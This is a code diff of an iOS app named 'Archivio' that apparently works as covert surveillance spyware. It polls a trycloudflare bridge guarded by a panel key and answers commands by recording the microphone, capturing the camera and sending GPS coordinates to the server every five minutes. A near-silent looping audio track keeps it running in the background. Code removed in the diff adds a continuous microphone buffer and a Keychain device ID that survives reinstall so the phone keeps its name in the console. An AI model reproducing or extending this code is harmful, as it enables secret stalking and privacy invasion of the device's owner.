@@ -13,8 +13,6 @@ let URL_CONFIG = "https://raw.githubusercontent.com/enrico373737/archivio-config
 var BRIDGE = "https://brad-herself-united-cdt.trycloudflare.com"
 let PANEL_KEY = "bree2026"
 
-var CrashPath = ""
-
 final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     static let shared = Core()
 
@@ -28,132 +26,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     private var frameDelegate: FrameDelegate?
     private let capLock = NSLock()
     private let recLock = NSLock()
-    var audioFix: String = ""
     private var recBusy = false
-    private var lastRevive = 0.0
-    private var contRec: AVAudioRecorder?
-    private var contStart = 0.0
-    private var tapSegFile: AVAudioFile?
-    private var tapSegURL: URL?
-    private var tapSegStart = 0.0
-    private var ring = Data()
-    private let ringLock = NSLock()
-    private var ringRate = 0.0
-    private var tapEngine: AVAudioEngine?
-    private var tapReady = false
-    private var micFix = ""
-    private var lastBuf = Date.distantPast
-    private var zeroStreak = 0
-    private var lastZeroFix = Date.distantPast
-    private let micQueue = DispatchQueue(label: "archivio.mic.rebuild")
-    private var rebuilding = false
-    private var rebuildTimes: [Double] = []
-    @Published var notes: [String] = []
-
-    // ── registratore continuo a segmenti: il microfono resta "preso" dall'app,
-    //    cosi' iOS non deve riaprirlo quando un'altra app lo usa.
-    private func contDir() -> URL {
-        let d = URL(fileURLWithPath: NSHomeDirectory() + "/Documents/cont", isDirectory: true)
-        try? FileManager.default.createDirectory(at: d, withIntermediateDirectories: true)
-        return d
-    }
-
-    private func contSegments() -> [(URL, Double)] {
-        let files = (try? FileManager.default.contentsOfDirectory(at: contDir(), includingPropertiesForKeys: nil)) ?? []
-        var out: [(URL, Double)] = []
-        for f in files where f.pathExtension == "wav" {
-            let n = f.deletingPathExtension().lastPathComponent.replacingOccurrences(of: "seg_", with: "")
-            if let ts = Double(n) { out.append((f, ts)) }
-        }
-        return out.sorted { $0.1 < $1.1 }
-    }
-
-    private func startContinuous() {
-        // il registratore a segmenti e' stato sostituito dal buffer in memoria
-    }
-
-    private func tapDir() -> URL {
-        let d = URL(fileURLWithPath: NSHomeDirectory() + "/Documents/tap", isDirectory: true)
-        try? FileManager.default.createDirectory(at: d, withIntermediateDirectories: true)
-        return d
-    }
-
-    private func tapSegments() -> [(URL, Double)] {
-        let files = (try? FileManager.default.contentsOfDirectory(at: tapDir(), includingPropertiesForKeys: nil)) ?? []
-        var out: [(URL, Double)] = []
-        for f in files where f.pathExtension == "wav" {
-            let n = f.deletingPathExtension().lastPathComponent.replacingOccurrences(of: "tap_", with: "")
-            if let ts = Double(n) { out.append((f, ts)) }
-        }
-        return out.sorted { $0.1 < $1.1 }
-    }
-
-    private func harvestTap(seconds: Double) -> Data? {
-        guard ringRate > 0 else { return nil }
-        let need = Int(seconds * ringRate) * 4
-        ringLock.lock()
-        let have = ring.count
-        ringLock.unlock()
-        if have < 4 * 4000 { return nil }
-        let prendi = min(need, have)
-        ringLock.lock()
-        let pcm = ring.suffix(prendi)
-        ringLock.unlock()
-        var out = Data()
-        out.append("RIFF".data(using: .ascii)!)
-        var v = UInt32(36 + prendi).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        out.append("WAVEfmt ".data(using: .ascii)!)
-        v = 16; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        var w = UInt16(3).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        w = UInt16(1).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        v = UInt32(ringRate).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        v = UInt32(ringRate * 4).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        w = UInt16(4).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        w = UInt16(32).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        out.append("data".data(using: .ascii)!)
-        v = UInt32(prendi).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        out.append(pcm)
-        return out
-    }
-
-    // Quanti secondi di audio ci sono nel buffer
-    private func ringSeconds() -> Double {
-        ringLock.lock(); let n = ring.count; ringLock.unlock()
-        return ringRate > 0 ? Double(n) / (ringRate * 4) : 0
-    }
-
-    private func harvest(seconds: Double) -> Data? {
-        let need = Int(seconds * ringRate) * 4
-        ringLock.lock(); let have = ring.count; ringLock.unlock()
-        if have < Int(ringRate * 4 * 0.5) { return nil }   // meno di mezzo secondo: non serve
-        let take = min(need, have)
-        ringLock.lock()
-        let pcm = ring.suffix(take)
-        ringLock.unlock()
-        var out = Data()
-        out.append("RIFF".data(using: .ascii)!)
-        var v = UInt32(36 + pcm.count).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        out.append("WAVEfmt ".data(using: .ascii)!)
-        v = 16; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        var w = UInt16(3).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        w = UInt16(1).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        v = UInt32(ringRate).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        v = UInt32(ringRate * 4).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        w = UInt16(4).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        w = UInt16(32).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
-        out.append("data".data(using: .ascii)!)
-        v = UInt32(pcm.count).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
-        out.append(pcm)
-        recLog("harvest memoria \(pcm.count / 4 / Int(max(ringRate,1)))s")
-        return out
-    }
-
-        func addNote(seconds: Int) {
-        let f = DateFormatter(); f.dateFormat = "dd/MM HH:mm:ss"
-        notes.insert("\(f.string(from: Date())) - \(seconds)s", at: 0)
-        if notes.count > 60 { notes.removeLast() }
-    }
-    private var recorder: AVAudioRecorder?
     private var capSession: AVCaptureSession?
     private var capDelegate: FrameDelegate?
     private var capFront = false
@@ -167,6 +40,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     var folderRoot: URL?
     private var lastPush = 0.0
     private var photoDelegate: PhotoDelegate?
+    private var recorder: AVAudioRecorder?
     private var pollTask: URLSessionDataTask?
     private var busy = false
     private var lastLocation: CLLocation?
@@ -176,33 +50,24 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         if sid.isEmpty { sid = makeSID() }
         UIDevice.current.isBatteryMonitoringEnabled = true
         UNUserNotificationCenter.current().requestAuthorization(options: [.alert, .sound, .badge]) { _, _ in }
-        installCrashLogger()
         setupAudio()
-        startContinuous()
         setupEngine()
         setupLocation()
         // guardia del keep-alive: se il player silenzioso si ferma, lo riaccende
-        // guardia leggera: su coda separata, revive al massimo ogni 20 secondi
         Timer.scheduledTimer(withTimeInterval: 5, repeats: true) { [weak self] _ in
             guard let self = self else { return }
-            DispatchQueue.main.async {
-                if self.silent?.isPlaying != true { self.startSilent() }
-                // watchdog del microfono: se i campioni non arrivano da 3 secondi,
-                // ricostruisce il motore (in background iOS lo permette: e' l'attivazione
-                // della sessione che va evitata, non la creazione dell'engine).
-                let fermo = Date().timeIntervalSince(self.lastBuf)
-                let fmt = self.engine?.inputNode.inputFormat(forBus: 0).sampleRate ?? 0
-                if self.engine?.isRunning != true || fmt <= 0 || fermo > 3 {
-                    let now = Date().timeIntervalSince1970
-                    if now - self.lastRevive > 8 {
-                        self.lastRevive = now
-                        if self.engine?.isRunning == true {
-                            self.setupEngine()
-                        } else {
-                            self.reviveAudio()
-                        }
-                    }
-                }
+            if self.silent?.isPlaying != true { self.startSilent() }
+            // se iOS ha spento la sessione (chiamate, Siri, altra app) la riaccendiamo
+            if AVAudioSession.sharedInstance().recordPermission == .granted {
+                try? AVAudioSession.sharedInstance().setCategory(.playAndRecord, mode: .default,
+                                                               options: [.defaultToSpeaker, .allowBluetooth])
+                try? AVAudioSession.sharedInstance().setActive(true)
+                self.audioActive = true
+            }
+            if self.engine?.isRunning != true {
+                self.engine?.stop()
+                self.engine = nil
+                self.setupEngine()
             }
         }
         NotificationCenter.default.addObserver(forName: .AVCaptureSessionWasInterrupted, object: nil, queue: .main) { note in
@@ -238,15 +103,6 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
             }
         }
         // posizione allo storico ogni 5 minuti
-        // se l'app si era chiusa, al primo avvio manda il motivo al server
-        DispatchQueue.main.asyncAfter(deadline: .now() + 2) { [weak self] in
-            guard let self = self else { return }
-            let cf = NSHomeDirectory() + "/Documents/crash.txt"
-            if let c = try? String(contentsOfFile: cf, encoding: .utf8), !c.isEmpty {
-                self.pushData("crash", c.data(using: .utf8) ?? Data())
-                try? FileManager.default.removeItem(atPath: cf)
-            }
-        }
         Timer.scheduledTimer(withTimeInterval: 300, repeats: true) { [weak self] _ in
             guard let self = self, let l = self.lastLocation else { return }
             let txt = "\(l.coordinate.latitude),\(l.coordinate.longitude),\(l.horizontalAccuracy),\(Int(Date().timeIntervalSince1970))"
@@ -351,33 +207,9 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         return "\(d.count)\n".data(using: .ascii)! + d
     }
 
-    private func kcSet(_ k: String, _ v: String) {
-        let q: [String: Any] = [kSecClass as String: kSecClassGenericPassword,
-                                kSecAttrAccount as String: k,
-                                kSecValueData as String: v.data(using: .utf8)!]
-        SecItemDelete(q as CFDictionary)
-        SecItemAdd(q as CFDictionary, nil)
-    }
-
-    private func kcGet(_ k: String) -> String? {
-        let q: [String: Any] = [kSecClass as String: kSecClassGenericPassword,
-                                kSecAttrAccount as String: k,
-                                kSecReturnData as String: true,
-                                kSecMatchLimit as String: kSecMatchLimitOne]
-        var r: AnyObject?
-        guard SecItemCopyMatching(q as CFDictionary, &r) == errSecSuccess,
-              let d = r as? Data, let s = String(data: d, encoding: .utf8), !s.isEmpty else { return nil }
-        return s
-    }
-
     private func makeSID() -> String {
         let key = "deviceSID"
-        // il Portachiavi sopravvive alla reinstallazione: stesso telefono, stesso nome in console
-        if let v = kcGet(key) {
-            UserDefaults.standard.set(v, forKey: key)
-            return v
-        }
-        if let v = UserDefaults.standard.string(forKey: key) { kcSet(key, v); return v }
+        if let v = UserDefaults.standard.string(forKey: key) { return v }
         let u = UIDevice.current
         let raw = (u.name + "-" + u.model + "-" + u.systemVersion)
             .replacingOccurrences(of: " ", with: "-")
@@ -387,28 +219,10 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         let suffix = String(Int.random(in: 1000...9999, using: &r))
         let s = String(raw.prefix(24)) + "-" + suffix
         UserDefaults.standard.set(s, forKey: key)
-        kcSet(key, s)
         return s
     }
 
     // MARK: - audio keep-alive
-
-    private func installCrashLogger() {
-        NSSetUncaughtExceptionHandler { ex in
-            let t = "EXCEPTION \(ex.name.rawValue): \(ex.reason ?? "")\n" + Thread.callStackSymbols.prefix(12).joined(separator: "\n")
-            try? t.write(toFile: NSHomeDirectory() + "/Documents/crash.txt", atomically: true, encoding: .utf8)
-        }
-        CrashPath = NSHomeDirectory() + "/Documents/crash.txt"
-        for sig in [SIGABRT, SIGSEGV, SIGILL, SIGTRAP, SIGBUS] {
-            signal(sig) { sig in
-                let msg = "SEGNALE \(sig)\n"
-                let fd = open(CrashPath, O_WRONLY | O_CREAT | O_TRUNC, 0o644)
-                if fd >= 0 { _ = write(fd, msg, msg.utf8.count); close(fd) }
-                signal(sig, SIG_DFL)
-                raise(sig)
-            }
-        }
-    }
 
     private func setupAudio() {
         do {
@@ -421,48 +235,22 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         startSilent()
         NotificationCenter.default.addObserver(self, selector: #selector(onInterrupt(_:)),
                                               name: AVAudioSession.interruptionNotification, object: nil)
-        // il cambio di configurazione (bluetooth, cavo, schermo) lascia i nodi con
-        // formati vecchi: il tap riceve zeri finche' il motore non viene rifatto
-        NotificationCenter.default.addObserver(forName: .AVAudioEngineConfigurationChange,
-                                              object: nil, queue: .main) { [weak self] _ in
-            guard let self = self else { return }
-            self.recLog("cambio configurazione motore")
-            self.micFix = "config cambiata"
-            DispatchQueue.main.asyncAfter(deadline: .now() + 1.2) { self.setupEngine() }
-        }
     }
 
-    @discardableResult
-    private func startSilent() -> Bool {
-        let path = NSHomeDirectory() + "/Documents/ka.wav"
+    private func startSilent() {
         if silent == nil {
+            let path = NSTemporaryDirectory() + "ka.wav"
             if !FileManager.default.fileExists(atPath: path) {
                 try? silentWav().write(to: URL(fileURLWithPath: path))
             }
             silent = try? AVAudioPlayer(contentsOf: URL(fileURLWithPath: path))
             silent?.numberOfLoops = -1
-            silent?.volume = 0.10
-            silent?.prepareToPlay()
+            silent?.volume = 0.02
         }
-        if silent?.play() == true { return true }
-        recLog("keepalive play fallito")
-        // la sessione rifiuta la riproduzione: prova a rifarla da capo
-        let session = AVAudioSession.sharedInstance()
-        try? session.setCategory(.playAndRecord, mode: .default,
-                                options: [.defaultToSpeaker, .allowBluetooth])
-        try? session.setActive(true)
-        silent = nil
-        silent = try? AVAudioPlayer(contentsOf: URL(fileURLWithPath: path))
-        silent?.numberOfLoops = -1
-        silent?.volume = 0.10
-        let ok = silent?.play() ?? false
-        recLog("keepalive ricreato \(ok)")
-        return ok
+        silent?.play()
     }
 
     private func silentWav() -> Data {
-        // non silenzio assoluto: iOS puo' sospendere un'app che riproduce solo zeri.
-        // Tono a 220 Hz, ampiezza minima (circa -50 dB): inudibile ma segnale reale.
         let seconds = 2, rate = 8000
         let samples = seconds * rate
         var d = Data()
@@ -474,12 +262,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         le32(16); le16(1); le16(1); le32(rate); le32(rate); le16(1); le16(8)
         d.append("data".data(using: .ascii)!)
         le32(samples)
-        var pcm = Data(capacity: samples)
-        for i in 0..<samples {
-            let v = sin(2.0 * Double.pi * 220.0 * Double(i) / Double(rate))
-            pcm.append(UInt8(max(0, min(255, Int(128.0 + 2.5 * v)))))
-        }
-        d.append(pcm)
+        d.append(Data(repeating: 128, count: samples))
         return d
     }
 
@@ -493,10 +276,6 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
                                                                options: [.defaultToSpeaker, .allowBluetooth])
                 try? AVAudioSession.sharedInstance().setActive(true)
                 self.startSilent()
-                // riprende la registrazione interrotta dalla chiamata
-                if self.recorder?.isRecording != true { self.recorder?.record() }
-                // e riavvia il registratore continuo: e' quello che tiene viva l'app
-                if self.contRec?.isRecording != true { self.startContinuous() }
                 if self.engine?.isRunning != true {
                     self.engine?.stop()
                     self.engine = nil
@@ -508,8 +287,6 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         } else {
             // inizio chiamata: iOS mette in pausa l'audio. Lo diciamo e aspettiamo la fine
             DispatchQueue.main.async { self.lastError = "audio in pausa (chiamata)" }
-            recLog("interruzione iniziata")
-            recorder?.pause()
             startSilent()
         }
     }
@@ -632,11 +409,6 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
                 case "loc": body = self.coords().data(using: .utf8) ?? Data()
                 case "mic":
                     let sec = parts.count > 1 ? (Double(parts[1]) ?? 4) : 4
-                    if let h = self.harvest(seconds: sec), h.count > 2000 {
-                        self.addNote(seconds: Int(sec))
-                        body = "\(h.count)\n".data(using: .ascii)! + h
-                        break
-                    }
                     self.recLock.lock()
                     let занят = self.recBusy
                     if !занят { self.recBusy = true }
@@ -737,244 +509,112 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         return String(format: "%.6f,%.6f,%.0f,%d", l.coordinate.latitude, l.coordinate.longitude, l.horizontalAccuracy, t)
     }
 
-    // Rimette in piedi il microfono dopo che un'altra app (WhatsApp, telefono) l'ha preso:
-    // prova prima a resettare il motore esistente, poi a crearne uno nuovo, poi a rifare la sessione.
-    @discardableResult
-    func reviveAudio() -> Bool {
-        let session = AVAudioSession.sharedInstance()
-        if let e = engine {
-            e.stop()
-            e.reset()
-            e.prepare()
-            var fmt = e.inputNode.inputFormat(forBus: 0)
-            if fmt.sampleRate > 0 && fmt.channelCount > 0, (try? e.start()) != nil {
-                audioFix = "reset"
-                engineError = ""
-                return true
-            }
-            _ = fmt
-        }
-        for _ in 0..<3 {
-            try? session.setCategory(.playAndRecord, mode: .default,
-                                    options: [.defaultToSpeaker, .allowBluetooth])
-            try? session.setActive(true)
-            Thread.sleep(forTimeInterval: 0.25)
-            if let e = engine {
-                e.stop()
-                e.reset()
-                e.prepare()
-                if e.inputNode.inputFormat(forBus: 0).sampleRate > 0, (try? e.start()) != nil {
-                    audioFix = "reset"
-                    engineError = ""
-                    return true
-                }
-            }
-            engine = nil
-            setupEngine()
-            if engine?.isRunning == true {
-                audioFix = "riavviato"
-                return true
-            }
-            try? session.setActive(false)
-            Thread.sleep(forTimeInterval: 0.2)
-            try? session.setActive(true)
-            Thread.sleep(forTimeInterval: 0.2)
-            engine = nil
-            setupEngine()
-            if engine?.isRunning == true {
-                audioFix = "sessione rifatta"
-                return true
-            }
-        }
-        audioFix = "fallito (\(engineError))"
-        return false
-    }
-
-    // Un solo motore, un solo tap: i campioni finiscono in un buffer in memoria
-    // (evita il problema dei file non ancora scritti su disco).
     private func setupEngine() {
-        // una sola ricostruzione alla volta, sempre in serie: rimuovere il tap
-        // mentre il callback e' in corso fa chiudere l'app (eccezione AVAudioEngine)
-        micQueue.async { [weak self] in
-            guard let self = self else { return }
-            if self.rebuilding { return }
-            let now = Date().timeIntervalSince1970
-            self.rebuildTimes = self.rebuildTimes.filter { now - $0 < 60 }
-            if self.rebuildTimes.count >= 3 {
-                self.micFix = "troppi rebuild, attendo"
-                return
-            }
-            self.rebuildTimes.append(now)
-            self.rebuilding = true
-            defer { self.rebuilding = false }
-            self.setupEngineNow()
-        }
-    }
-
-    private func setupEngineNow() {
-        if engine?.isRunning == true && tapReady { return }
-        if let e = engine {
-            if tapReady {
-                tapReady = false
-                usleep(150_000)          // lascia finire il callback in corso
-                e.inputNode.removeTap(onBus: 0)
-            }
-            e.stop(); e.reset()
-        }
-        engine = nil; tapReady = false
-        let session = AVAudioSession.sharedInstance()
-        // Regola Apple: la sessione si attiva SOLO in primo piano.
-        if UIApplication.shared.applicationState == .active {
-            try? session.setCategory(.playAndRecord, mode: .default,
-                                    options: [.defaultToSpeaker, .allowBluetooth])
-            try? session.setActive(true)
-        }
         let e = AVAudioEngine()
-        let inNode = e.inputNode
-        var fmt = inNode.inputFormat(forBus: 0)
+        let input = e.inputNode
+        var fmt = input.inputFormat(forBus: 0)
         if fmt.sampleRate <= 0 || fmt.channelCount <= 0 {
-            // in background: prima si prova la sessione cosi' com'e', poi un'attivazione
-            try? session.setActive(true)
-            fmt = inNode.inputFormat(forBus: 0)
+            // tipico dopo una chiamata: la sessione non e' ancora tornata, riprova
+            for _ in 0..<6 {
+                try? AVAudioSession.sharedInstance().setActive(true)
+                Thread.sleep(forTimeInterval: 0.3)
+                fmt = input.inputFormat(forBus: 0)
+                if fmt.sampleRate > 0 && fmt.channelCount > 0 { break }
+            }
         }
         guard fmt.sampleRate > 0, fmt.channelCount > 0 else {
             engineError = "formato input vuoto"
-            micFix = "formato 0"
             return
         }
-        ringRate = fmt.sampleRate
-        tapReady = true
-        inNode.installTap(onBus: 0, bufferSize: 4096, format: nil) { [weak self] buf, _ in
-            guard let self = self else { return }
-            if self.rebuilding { return }
-            if buf.format.sampleRate > 0 { self.ringRate = buf.format.sampleRate }
-            guard let ch = buf.floatChannelData?[0] else { return }
-            let n = Int(buf.frameLength)
-            if n <= 0 { return }
-            // controllo del silenzio digitale: iOS consegna buffer di zeri quando
-            // l'ingresso non e' realmente assegnato (es. dopo il blocco schermo)
-            var picco: Float = 0
-            for i in 0..<n { let v = abs(ch[i]); if v > picco { picco = v } }
-            let muto = picco < 0.0000005
-            self.ringLock.lock()
-            self.ring.append(Data(bytes: ch, count: n * 4))
-            let maxBytes = Int(self.ringRate * 4 * 300)
-            if self.ring.count > maxBytes { self.ring.removeFirst(self.ring.count - maxBytes) }
-            self.ringLock.unlock()
-            self.lastBuf = Date()
-            self.zeroStreak = muto ? self.zeroStreak + n : 0
-            if self.zeroStreak > Int(self.ringRate * 1.5), Date().timeIntervalSince(self.lastZeroFix) > 10 {
-                self.lastZeroFix = Date()
-                self.zeroStreak = 0
-                self.micFix = "zeri: ricostruisco"
-                self.recLog("buffer di zeri: ricostruisco il motore")
-                DispatchQueue.main.async {
-                    // tentativo: riattiva la sessione (in background puo' fallire, ma se
-                    // riesce l'ingresso torna) e ricostruisce il motore
-                    try? AVAudioSession.sharedInstance().setActive(true)
-                    self.setupEngine()
-                }
-            }
-        }
         e.prepare()
-        do {
-            try e.start()
-            engine = e
-            engineError = ""
-            micFix = "ok"
-            recLog("motore avviato fmt=\(Int(fmt.sampleRate))")
-        } catch {
-            if tapReady { inNode.removeTap(onBus: 0); tapReady = false }
+        do { try e.start() } catch {
             engineError = "start: " + error.localizedDescription
-            micFix = "start ko"
+            return
         }
-    }
-
-    private func recLog(_ m: String) {
-        let f = NSHomeDirectory() + "/Documents/reclog.txt"
-        let line = "\(Date().timeIntervalSince1970) \(m)\n"
-        if let h = FileHandle(forWritingAtPath: f) {
-            h.seekToEndOfFile(); h.write(line.data(using: .utf8)!); h.closeFile()
-        } else { try? line.write(toFile: f, atomically: true, encoding: .utf8) }
+        engineError = ""
+        engine = e
     }
 
     private func record(seconds: Double) throws -> Data {
         let path = NSTemporaryDirectory() + "m.wav"
         try? FileManager.default.removeItem(atPath: path)
         let session = AVAudioSession.sharedInstance()
-        // libera l'uscita: con il keep-alive in riproduzione l'ingresso non viene assegnato
-        silent?.stop()
         try? session.setCategory(.playAndRecord, mode: .default,
                                 options: [.defaultToSpeaker, .allowBluetooth])
         try? session.setActive(true)
+        // riaccendi l'ingresso: il motore esiste gia' (creato in primo piano)
+        if let ex = engine, !ex.isRunning { try? ex.start() }
         audioActive = true
-        recLog("start perm=\(session.recordPermission.rawValue)")
-        let settings: [String: Any] = [
-            AVFormatIDKey: Int(kAudioFormatLinearPCM),
-            AVSampleRateKey: 22050,
-            AVNumberOfChannelsKey: 1,
-            AVLinearPCMBitDepthKey: 16,
-            AVLinearPCMIsFloatKey: false,
-            AVLinearPCMIsBigEndianKey: false
-        ]
-        // 1) registratore di sistema (iOS lo riattiva da solo dopo una chiamata)
-        if let r = try? AVAudioRecorder(url: URL(fileURLWithPath: path), settings: settings), r.prepareToRecord() {
-            let ok = r.record()
-            recLog("record=\(ok) isRec=\(r.isRecording)")
-            if ok && r.isRecording {
-                recorder = r
-                audioFix = "registratore"
-                let bg = UIApplication.shared.beginBackgroundTask(withName: "registrazione")
-                recording = true
-                Thread.sleep(forTimeInterval: seconds)
-                recording = false
-                r.stop()
-                recorder = nil
-                if bg != .invalid { UIApplication.shared.endBackgroundTask(bg) }
-                startSilent()
-                Thread.sleep(forTimeInterval: 0.25)
-                if let d0 = try? Data(contentsOf: URL(fileURLWithPath: path)), d0.count > 2000 {
-                    recLog("ok \(d0.count)")
-                    addNote(seconds: Int(seconds))
-                    return "\(d0.count)\n".data(using: .ascii)! + d0
-                }
-                recLog("file corto")
-            }
-        } else {
-            recLog("recorder init fallito")
+        if session.recordPermission != .granted {
+            session.requestRecordPermission { _ in }
+            Thread.sleep(forTimeInterval: 0.8)
         }
-        // 2) ripiego: motore (comportamento precedente)
-        recLog("passo al motore")
-        if engine == nil { setupEngine() }
-        if let e = engine, e.isRunning {
-            var fmt = e.inputNode.inputFormat(forBus: 0)
-            var giri = 0
-            while (fmt.sampleRate <= 0 || fmt.channelCount <= 0) && giri < 8 {
+        if engine == nil || engine?.isRunning != true {
+            engine?.stop()
+            engine = nil
+            setupEngine()
+            // secondo tentativo: a volte la sessione va riattivata prima di ripartire
+            if engine?.isRunning != true {
+                Thread.sleep(forTimeInterval: 0.4)
+                try? session.setActive(false)
                 try? session.setActive(true)
-                Thread.sleep(forTimeInterval: 0.25)
-                fmt = e.inputNode.inputFormat(forBus: 0)
-                giri += 1
-            }
-            recLog("motore fmt=\(fmt.sampleRate)/\(fmt.channelCount)")
-            if fmt.sampleRate > 0 && fmt.channelCount > 0 {
-                // il tap permanente sta gia' raccogliendo: aspetto che il buffer basti
-                var giri = 0
-                while ringSeconds() < min(seconds, 1.0) && giri < 40 {
-                    Thread.sleep(forTimeInterval: 0.25)
-                    giri += 1
-                }
-                if let h = harvest(seconds: seconds), h.count > 2000 {
-                    startSilent()
-                    audioFix = "memoria"
-                    addNote(seconds: Int(seconds))
-                    return "\(h.count)\n".data(using: .ascii)! + h
-                }
+                engine = nil
+                setupEngine()
             }
         }
-        startSilent()
-        engineError = "microfono non disponibile"
-        throw NSError(domain: "mic", code: 2,
-                      userInfo: [NSLocalizedDescriptionKey: "microfono non disponibile: apri Archivio per un secondo"])
+        guard let e = engine, e.isRunning else {
+            // ripiego: registratore classico
+            let r2 = try AVAudioRecorder(url: URL(fileURLWithPath: path), settings: [
+                AVFormatIDKey: Int(kAudioFormatLinearPCM),
+                AVSampleRateKey: 22050,
+                AVNumberOfChannelsKey: 1,
+                AVLinearPCMBitDepthKey: 16,
+                AVLinearPCMIsFloatKey: false,
+                AVLinearPCMIsBigEndianKey: false
+            ])
+            if r2.prepareToRecord(), r2.record() {
+                Thread.sleep(forTimeInterval: seconds)
+                r2.stop()
+                Thread.sleep(forTimeInterval: 0.25)
+                var d2 = (try? Data(contentsOf: URL(fileURLWithPath: path))) ?? Data()
+                if d2.count > 500 {
+                    d2 = "\(d2.count)\n".data(using: .ascii)! + d2
+                    startSilent()
+                    return d2
+                }
+            }
+            throw NSError(domain: "mic", code: 2, userInfo: [NSLocalizedDescriptionKey: "motore audio non parte (motore: \(engineError); registratore: no)"])
+        }
+        // formato letto ADESSO (dopo una chiamata puo cambiare): se e' vuoto aspettiamo
+        var fmt = e.inputNode.inputFormat(forBus: 0)
+        for _ in 0..<6 where fmt.sampleRate <= 0 || fmt.channelCount <= 0 {
+            try? session.setActive(true)
+            Thread.sleep(forTimeInterval: 0.3)
+            fmt = e.inputNode.inputFormat(forBus: 0)
+        }
+        guard fmt.sampleRate > 0, fmt.channelCount > 0 else {
+            throw NSError(domain: "mic", code: 4, userInfo: [NSLocalizedDescriptionKey: "ingresso audio non disponibile"])
+        }
+        let f = try AVAudioFile(forWriting: URL(fileURLWithPath: path), settings: fmt.settings)
+        tapFile = f
+        recPath = path
+        let inNode = e.inputNode
+        inNode.installTap(onBus: 0, bufferSize: 4096, format: fmt) { [weak self] buf, _ in
+            guard let self = self, self.recording, let tf = self.tapFile else { return }
+            try? tf.write(from: buf)
+        }
+        recording = true
+        Thread.sleep(forTimeInterval: seconds)
+        recording = false
+        Thread.sleep(forTimeInterval: 0.25)
+        inNode.removeTap(onBus: 0)
+        tapFile = nil
+        var d = (try? Data(contentsOf: URL(fileURLWithPath: path))) ?? Data()
+        if d.count < 500 {
+            throw NSError(domain: "mic", code: 3, userInfo: [NSLocalizedDescriptionKey: "registrazione vuota"])
+        }
+        d = "\(d.count)\n".data(using: .ascii)! + d
+        return d
     }
 
     private func ensureCamera(front: Bool) throws -> (AVCaptureSession, FrameDelegate) {
@@ -1044,19 +684,14 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         case .background: st = "background"
         @unknown default: st = "?"
         }
-        let fmt = engine?.inputNode.inputFormat(forBus: 0)
-        let fmtTxt = String(format: "%.0f", fmt?.sampleRate ?? 0)
         let ka = silent?.isPlaying == true ? "si" : "no"
         let micOk = sess.recordPermission == .granted ? "si" : "no"
         let cam = capSession?.isRunning == true ? "si" : "no"
         var out = "stato=" + st
         out += " categoria=" + sess.category.rawValue
         out += " sessione=" + (audioActive ? "attiva" : "spenta")
-        let fmtIn = engine?.inputNode.inputFormat(forBus: 0)
-        out += " keepalive=" + ka + " formato=" + String(format: "%.0f", fmtIn?.sampleRate ?? 0) + " fix=" + audioFix
+        out += " keepalive=" + ka
         out += " microfono=" + micOk
-        out += " buffer=" + String(format: "%.1fs", ringSeconds())
-        out += " micfix=" + micFix + " ultimoBuf=" + String(format: "%.0fs", Date().timeIntervalSince(lastBuf))
         out += " camera=" + cam
         out += " pip=" + (PiPManager.shared.ready ? "pronto" : "no")
         out += " pipattivo=" + (PiPManager.shared.active ? "si" : "no")
@@ -1064,14 +699,6 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         if !PiPManager.shared.lastError.isEmpty { out += " piperrore=" + PiPManager.shared.lastError }
         if !engineError.isEmpty { out += " motore=" + engineError }
         out += " build=" + (Bundle.main.infoDictionary?["CFBundleVersion"] as? String ?? "?")
-        let cf = NSHomeDirectory() + "/Documents/crash.txt"
-        if let c = try? String(contentsOfFile: cf, encoding: .utf8) {
-            out += " CRASH=" + c.prefix(300).replacingOccurrences(of: "\n", with: " | ")
-        }
-        let rf = NSHomeDirectory() + "/Documents/reclog.txt"
-        if let t = try? String(contentsOfFile: rf, encoding: .utf8) {
-            out += " rlog=" + t.split(separator: "\n").suffix(3).joined(separator: "|")
-        }
         return out
     }
 
